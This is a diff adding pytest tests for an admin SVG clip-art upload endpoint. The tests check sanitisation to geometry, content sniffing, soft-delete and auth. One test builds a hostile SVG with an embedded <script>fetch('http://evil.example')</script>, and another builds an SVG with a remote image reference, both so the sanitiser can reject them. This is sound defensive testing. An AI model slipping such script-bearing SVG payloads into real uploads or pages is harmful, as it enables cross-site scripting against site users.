@@ -5,7 +5,8 @@ These exercise the admin write surface over the T1 configurator inventory agains
 wrong-role / missing-token); create→public-list loops for stoles and vinyl colours; update +
 soft-delete (deactivate) removing a row from the T3 public read API (the §11/§15 proof); and font
 upload validated by magic bytes with only a URL + hash persisted (never base64, §13.3/§13.6),
-including the duplicate-family conflict.
+including the duplicate-family conflict; and clip-art upload, where the SVG is sanitised to
+geometry and the document itself is discarded (§13.6, Rule 1).
 
 An admin session is established by inserting a ``role=admin`` user directly and logging in over
 HTTP, exactly as ``test_admin_products`` does.
@@ -20,6 +21,8 @@ from app.core.config import settings
 from app.core.security import hash_password
 from app.models.configurator import VinylFinish
 from app.models.user import User, UserRole
+from fontTools.pens.boundsPen import BoundsPen
+from fontTools.svgLib.path import parse_path
 from httpx import AsyncClient
 from sqlalchemy.ext.asyncio import AsyncSession
 
@@ -27,6 +30,14 @@ pytestmark = pytest.mark.db
 
 # A minimal WOFF2 magic-byte header — enough for the content sniffer (§13.6).
 _WOFF2_BYTES = b"wOF2" + b"\x00" * 60
+
+
+def _clip_art_svg(*, extra: str = "") -> bytes:
+    """A small two-contour mark, optionally carrying something the sanitiser must refuse."""
+    return (
+        '<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 120 96">'
+        f'{extra}<path d="M0 30 L60 4 L120 30 L60 56 Z"/><circle cx="60" cy="76" r="12"/></svg>'
+    ).encode()
 
 
 def _files_under(root: Path, pattern: str = "*") -> list[Path]:
@@ -290,3 +301,168 @@ async def test_font_upload_duplicate_family_conflicts(
     assert dup.json()["detail"] == {"code": "admin.font_family_taken"}
     # The rejected create must not leave an orphan object — only the first font's file remains.
     assert len(_files_under(tmp_path, "*.woff2")) == 1
+
+
+# --- Clip art ---------------------------------------------------------------
+
+
+async def test_clip_art_upload_stores_normalised_geometry_only(
+    db_session: AsyncSession,
+    auth_client: AsyncClient,
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+) -> None:
+    monkeypatch.setattr(settings, "storage_local_root", str(tmp_path))
+    headers = await _login_admin(db_session, auth_client)
+
+    resp = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("cap.svg", _clip_art_svg(), "image/svg+xml")},
+        data={"name_ar": "قبعة", "name_en": "Cap", "category": "graduation"},
+        headers=headers,
+    )
+    assert resp.status_code == 201, resp.text
+    body = resp.json()
+    assert (body["name_ar"], body["name_en"]) == ("قبعة", "Cap")  # bilingual round-trip (§12)
+    assert body["category"] == "graduation" and body["is_active"] is True
+
+    # What is persisted is *geometry*, not the uploaded document: a path in millimetres whose
+    # bounding box starts at the origin, re-read from the stored string itself (CONVENTIONS §7).
+    pen = BoundsPen(None)
+    parse_path(body["svg_path"], pen)
+    x_min, y_min, x_max, y_max = pen.bounds
+    # To the emitted path's own 3-decimal precision (see tests/test_svgclipart.py).
+    assert (x_min, y_min) == pytest.approx((0.0, 0.0), abs=1e-3)
+    assert x_max <= body["view_width_mm"] + 1e-3 and y_max <= body["view_height_mm"] + 1e-3
+    assert len(body["content_sha256"]) == 64
+    # The upload itself is discarded — nothing unsanitised is ever stored or servable.
+    assert not _files_under(tmp_path), "the uploaded SVG must not be written to storage"
+
+
+async def test_clip_art_upload_rejects_script(
+    db_session: AsyncSession, auth_client: AsyncClient
+) -> None:
+    headers = await _login_admin(db_session, auth_client)
+    hostile = _clip_art_svg(extra="<script>fetch('http://evil.example')</script>")
+
+    resp = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("cap.svg", hostile, "image/svg+xml")},
+        data={"name_ar": "قبعة", "name_en": "Hostile", "category": "graduation"},
+        headers=headers,
+    )
+    assert resp.status_code == 422
+    # A code per cause: the admin is told what to fix, never silently stripped (§13.1).
+    assert resp.json()["detail"] == {"code": "admin.clip_art_active_content"}
+
+    listed = await auth_client.get("/admin/configurator/clip-art", headers=headers)
+    assert "Hostile" not in [c["name_en"] for c in listed.json()]
+
+
+async def test_clip_art_upload_rejects_remote_image(
+    db_session: AsyncSession, auth_client: AsyncClient
+) -> None:
+    headers = await _login_admin(db_session, auth_client)
+    remote = b'<svg xmlns="http://www.w3.org/2000/svg"><image href="http://e.test/x.png"/></svg>'
+
+    resp = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("mark.svg", remote, "image/svg+xml")},
+        data={"name_ar": "علامة", "name_en": "Remote", "category": "graduation"},
+        headers=headers,
+    )
+    assert resp.status_code == 422
+    assert resp.json()["detail"] == {"code": "admin.clip_art_external_reference"}
+
+
+async def test_clip_art_upload_rejects_non_svg_by_content(
+    db_session: AsyncSession, auth_client: AsyncClient
+) -> None:
+    headers = await _login_admin(db_session, auth_client)
+    # A .svg filename carrying something else — validated by content, not extension (§13.6).
+    resp = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("mark.svg", b"\x89PNG\r\n\x1a\n not an svg", "image/svg+xml")},
+        data={"name_ar": "علامة", "name_en": "Fake", "category": "graduation"},
+        headers=headers,
+    )
+    assert resp.status_code == 415
+    assert resp.json()["detail"] == {"code": "admin.clip_art_not_svg"}
+
+
+async def test_clip_art_update_and_deactivate(
+    db_session: AsyncSession, auth_client: AsyncClient
+) -> None:
+    headers = await _login_admin(db_session, auth_client)
+    created = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("cap.svg", _clip_art_svg(), "image/svg+xml")},
+        data={"name_ar": "قبعة", "name_en": "Cap", "category": "graduation"},
+        headers=headers,
+    )
+    assert created.status_code == 201, created.text
+    mark = created.json()
+
+    patched = await auth_client.patch(
+        f"/admin/configurator/clip-art/{mark['id']}",
+        json={"name_ar": "قبعة التخرج", "category": "ceremony"},
+        headers=headers,
+    )
+    assert patched.status_code == 200, patched.text
+    assert patched.json()["name_ar"] == "قبعة التخرج"
+    assert patched.json()["category"] == "ceremony"
+    assert patched.json()["name_en"] == "Cap"  # untouched field preserved
+    # Geometry is derived from the upload, so a metadata PATCH cannot disturb it.
+    assert patched.json()["svg_path"] == mark["svg_path"]
+    assert patched.json()["content_sha256"] == mark["content_sha256"]
+
+    # Soft-delete only: a frozen order's design resolves its mark by id (phase-5 Q3), so the row
+    # must survive deactivation.
+    deleted = await auth_client.delete(
+        f"/admin/configurator/clip-art/{mark['id']}", headers=headers
+    )
+    assert deleted.status_code == 200 and deleted.json()["is_active"] is False
+    admin_list = await auth_client.get("/admin/configurator/clip-art", headers=headers)
+    assert mark["id"] in [c["id"] for c in admin_list.json()]
+
+
+async def test_clip_art_get_unknown_id(db_session: AsyncSession, auth_client: AsyncClient) -> None:
+    headers = await _login_admin(db_session, auth_client)
+    resp = await auth_client.get("/admin/configurator/clip-art/999999", headers=headers)
+    assert resp.status_code == 404
+    assert resp.json()["detail"] == {"code": "admin.clip_art_not_found"}
+
+
+async def test_clip_art_create_requires_admin(auth_client: AsyncClient) -> None:
+    resp = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("cap.svg", _clip_art_svg(), "image/svg+xml")},
+        data={"name_ar": "قبعة", "name_en": "Cap", "category": "graduation"},
+    )
+    assert resp.status_code == 401
+    assert resp.json()["detail"] == {"code": "auth.not_authenticated"}
+
+
+async def test_clip_art_added_at_runtime_needs_no_code_change(
+    db_session: AsyncSession, auth_client: AsyncClient
+) -> None:
+    """Rule 4, stated as a test: a new mark is a row.
+
+    The seeded categories and names are data; a category this codebase has never heard of is
+    accepted and read back unchanged, so the shop's library is not a list somebody maintains in
+    Python.
+    """
+    headers = await _login_admin(db_session, auth_client)
+    created = await auth_client.post(
+        "/admin/configurator/clip-art",
+        files={"file": ("crest.svg", _clip_art_svg(), "image/svg+xml")},
+        data={"name_ar": "شعار الكلية", "name_en": "Faculty Crest", "category": "faculty-crests"},
+        headers=headers,
+    )
+    assert created.status_code == 201, created.text
+    assert created.json()["category"] == "faculty-crests"
+
+    fetched = await auth_client.get(
+        f"/admin/configurator/clip-art/{created.json()['id']}", headers=headers
+    )
+    assert fetched.json()["name_ar"] == "شعار الكلية"
